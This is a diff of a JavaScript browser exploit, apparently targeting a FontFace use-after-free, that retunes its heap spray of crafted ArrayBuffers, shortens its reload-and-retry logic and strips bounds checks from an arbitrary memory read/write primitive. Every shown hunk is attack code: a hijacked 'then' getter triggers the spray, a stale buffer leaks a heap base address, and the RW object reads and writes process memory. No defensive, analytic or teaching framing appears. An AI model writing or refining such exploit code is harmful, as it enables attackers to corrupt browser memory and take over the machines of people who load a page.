@@ -37,11 +37,8 @@ function hx(u8,off,n){ var s=""; for(var i=0;i<n&&off+i<u8.length;i++){ var b=u8
 var ctx=null, armed=false, pool=[], fam="", fired=0, mode=0, craftT=0n, craftCap=1;
 var srcView=null;
 function swarm(){
-  /* Balanced heap pressure for 14.05: 4 sizes x 24 = 96 buffers.
-     This is kept below the rev98 pressure but above the confirmed miss point. */
-  pool=[];
-  for(var s=11;s<=14;s++){ ctx.font=s+"px "+fam; ctx.measureText("a"); var cnt=24; for(var k=0;k<cnt;k++){ var ab=new ArrayBuffer(896); if(mode===2){ var v=new DataView(ab); v.setBigUint64(192,craftT,true); v.setUint32(200,craftCap,true); v.setUint32(204,0,true);} pool.push(ab); } }
-  plog("X1408S-SWARM-CAP","n="+pool.length);
+  for(var s=11;s<=15;s++){ ctx.font=s+"px "+fam; ctx.measureText("a"); var cnt=(s===15?128:64); for(var k=0;k<cnt;k++){ var ab=new ArrayBuffer(896); if(mode===2){ var v=new DataView(ab); v.setBigUint64(192,craftT,true); v.setUint32(200,craftCap,true); v.setUint32(204,0,true);} pool.push(ab); } }
+
 }
 function installThen(proto){ Object.defineProperty(proto,"then",{configurable:true,get:function(){ fired++; if(!armed) return undefined; armed=false; try{swarm();}catch(e){plog("X1408S-SWARM-ERR",String(e));} return undefined; }}); }
 installThen(FontFace.prototype);
@@ -64,20 +61,7 @@ function run(){
 
     var hit=null;
     for(var n=0;n<pool.length&&!hit;n++){ var v=new DataView(pool[n]); for(var i=0;i<8;i++){ var R=88+104*i; if(R+32<=896&&v.getBigUint64(R+8,true)===0x0000000100000001n){ var self=v.getBigUint64(R,true); var acc=v.getBigUint64(R+24,true); hit={ab:pool[n],base:self-BigInt(R+16),acc:acc,n:n}; break; } } }
-    if(!hit){
-      plog("X1408S-S1","MISS fired="+fired+" poolLen="+pool.length);
-      try{
-        var s1Att=parseInt(sessionStorage.getItem("x1408s_s1_retry")||"0",10)||0;
-        if(s1Att<2){
-          sessionStorage.setItem("x1408s_s1_retry",""+(s1Att+1));
-          plog("X1408S-S1-RETRY","attempt="+(s1Att+1)+" ms=4000");
-          setTimeout(function(){ location.reload(); },4000);
-        }else{
-          plog("X1408S-S1-STOP","attempts=2");
-        }
-      }catch(e){ plog("X1408S-S1-RETRY-ERR",String(e)); }
-      return;
-    }
+    if(!hit){ plog("X1408S-S1","MISS fired="+fired); return; }
     var B=hit.base; var Bbig=B; var stale=hit.ab; var u8=new Uint8Array(stale); var dv=new DataView(stale);
     plog("X1408S-S1","B=0x"+B.toString(16)+" acc=0x"+hit.acc.toString(16));
     try{ sessionStorage.removeItem("x1408s_s1_retry"); }catch(e){}
@@ -413,8 +397,8 @@ function run(){
             var big=new DataView(srcView.buffer);
             var bufField=bufferPtr+BigInt(dataOff);
             var RW={ base:0n, view:null,
-              setWindow:function(base){ var nb=base & ~0xffffffffn; if(nb===this.base && this.view) return this; var bo=Number(bufField-heapBase); if(!Number.isSafeInteger(bo) || bo<0 || bo+8>srcView.buffer.byteLength) throw new RangeError("RW-window offset out of bounds: 0x"+bo.toString(16)); try{ big.setBigUint64(bo, nb, true); }catch(e){ plog("X1408S-RW-ERR",String(e)+" bo=0x"+bo.toString(16)+" nb=0x"+nb.toString(16)); throw e; } this.view=new DataView(srcView.buffer); this.base=nb; return this; },
-              _o:function(addr){ this.setWindow(addr); var o=Number(addr-this.base); if(!Number.isSafeInteger(o) || o<0 || o>=srcView.buffer.byteLength) throw new RangeError("RW-address offset out of bounds: 0x"+o.toString(16)); return o; },
+              setWindow:function(base){ var nb=base & ~0xffffffffn; if(nb===this.base && this.view) return this; big.setBigUint64(Number(bufField-heapBase), nb, true); this.view=new DataView(srcView.buffer); this.base=nb; return this; },
+              _o:function(addr){ this.setWindow(addr); return Number(addr-this.base); },
               read8:function(addr){ var o=this._o(addr); return this.view.getUint8(o); },
               read16:function(addr){ var o=this._o(addr); return this.view.getUint16(o,true); },
               read32:function(addr){ var o=this._o(addr); return this.view.getUint32(o,true); },
@@ -1762,7 +1746,7 @@ function run(){
                       acAtt++;
                       if(acCanRetry){ try{ sessionStorage.setItem("x1408s_try",""+acAtt); }catch(e){ acCanRetry=false; } }
                       plog("X1408S-RETRY","attempt="+acAtt);
-                      if(acCanRetry && acAtt<5){ plog("X1408S-RETRY-DELAY","ms=4000 attempt="+acAtt); setTimeout(function(){ location.reload(); }, 4000); }
+                      if(acCanRetry && acAtt<5){ setTimeout(function(){ location.reload(); }, 600); }
                     }
                     ;
                     return;
